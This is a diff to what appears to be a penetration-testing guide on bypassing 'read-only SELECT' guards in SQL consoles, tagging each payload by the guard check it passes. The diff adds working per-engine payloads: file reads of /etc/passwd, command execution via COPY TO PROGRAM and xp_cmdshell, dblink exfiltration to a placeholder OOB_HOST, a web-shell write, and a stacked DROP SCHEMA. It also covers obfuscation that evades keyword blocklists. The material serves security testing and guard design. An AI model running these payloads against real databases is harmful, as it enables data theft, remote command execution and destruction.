@@ -14,24 +14,35 @@ A growing class of apps *intends* to let a caller run arbitrary `SELECT`s — da
 - **BI / reporting / "SQL runner" consoles** that "only allow SELECT."
 - Anywhere a guard claims read-only but runs the statement on a login that is *not* itself least-privilege.
 
-## Techniques (well-formed reads that are not reads)
+## Techniques (well-formed statements a shape guard lets through)
 
-Reframe by engine — each is a single `SELECT`/statement a shape check passes:
+Reframe by engine. Not every payload defeats every guard — each is tagged with the
+weakest shape check it already passes:
+
+- **`[select]`** — begins with `SELECT`, so a `startswith("SELECT")` guard passes it.
+- **`[blocklist]`** — a `SELECT`/statement whose dangerous work is a function call, so
+  a write-keyword blocklist (`INSERT`/`UPDATE`/`DROP`/…) does not match it.
+- **`[stacked]`** — a second statement after `;`, which a single-statement or
+  read-only-transaction guard lets run unless it rejects multiple statements.
+
+A guard that parses the statement and rejects these by the function they call and the
+nodes they contain (see *False-positive avoidance*) refuses all three kinds.
 
 **PostgreSQL**
-- File read: `SELECT pg_read_file('/etc/passwd')`, `pg_read_binary_file(...)`, `lo_import('/etc/passwd')`
-- File **write**: `SELECT lo_export(lo_import('/etc/passwd'),'/tmp/x')`, `COPY (SELECT 1) TO PROGRAM 'id'`
-- Outbound / SSRF / exfil: `SELECT * FROM dblink('host=OOB_HOST','SELECT 1') AS t(x int)`
-- Re-enter executor / flip session: `query_to_xml('SELECT 1',true,false,'')`, `set_config('default_transaction_read_only','off',false)`
-- Transaction escape (stacked): `COMMIT; DROP SCHEMA public CASCADE;`
+- `[select]` `[blocklist]` File read: `SELECT pg_read_file('/etc/passwd')`, `pg_read_binary_file(...)`, `lo_import('/etc/passwd')`
+- `[select]` `[blocklist]` File **write**: `SELECT lo_export(lo_import('/etc/passwd'),'/tmp/x')`
+- `[blocklist]` Write / command (begins with `COPY`, not a blocked keyword): `COPY (SELECT 1) TO PROGRAM 'id'`
+- `[select]` `[blocklist]` Outbound / SSRF / exfil: `SELECT * FROM dblink('host=OOB_HOST','SELECT 1') AS t(x int)`
+- `[select]` `[blocklist]` Re-enter executor / flip session: `query_to_xml('SELECT 1',true,false,'')`, `set_config('default_transaction_read_only','off',false)`
+- `[stacked]` Transaction escape: `COMMIT; DROP SCHEMA public CASCADE;`
 
-**MSSQL** — `EXEC xp_cmdshell 'whoami'`; `SELECT * FROM OPENROWSET(BULK 'C:\\Windows\\win.ini', SINGLE_CLOB) x`; `OPENQUERY`/`OPENDATASOURCE` to a linked/attacker server; `sp_OACreate` (OLE)
+**MSSQL** (`[blocklist]`; these begin with `EXEC`/`SELECT`, not a write keyword) — `EXEC xp_cmdshell 'whoami'`; `SELECT * FROM OPENROWSET(BULK 'C:\\Windows\\win.ini', SINGLE_CLOB) x`; `OPENQUERY`/`OPENDATASOURCE` to a linked/attacker server; `sp_OACreate` (OLE)
 
-**MySQL/MariaDB** — `SELECT LOAD_FILE('/etc/passwd')`; `SELECT a INTO OUTFILE '/var/www/shell.php' FROM t`; `sys_exec('id')` (UDF)
+**MySQL/MariaDB** (`[select]` `[blocklist]`) — `SELECT LOAD_FILE('/etc/passwd')`; `SELECT a INTO OUTFILE '/var/www/shell.php' FROM t`; `sys_exec('id')` (UDF)
 
-**SQLite** — `SELECT load_extension('evil.so')`; `ATTACH DATABASE '/path/x.db' AS y`
+**SQLite** — `[select]` `[blocklist]` `SELECT load_extension('evil.so')`; `ATTACH DATABASE '/path/x.db' AS y`
 
-**Obfuscation to defeat name/keyword scans** — inline comments (`SELECT/**/pg_read_file(...)`), mixed case, whitespace before `(`, a write keyword hidden inside a string literal to probe brittle blocklists.
+**Obfuscation to defeat `[blocklist]` name/keyword scans** — inline comments (`SELECT/**/pg_read_file(...)`), mixed case, whitespace before `(`, a write keyword hidden inside a string literal to probe brittle blocklists.
 
 ## Confirmation (prove it, don't guess)
 
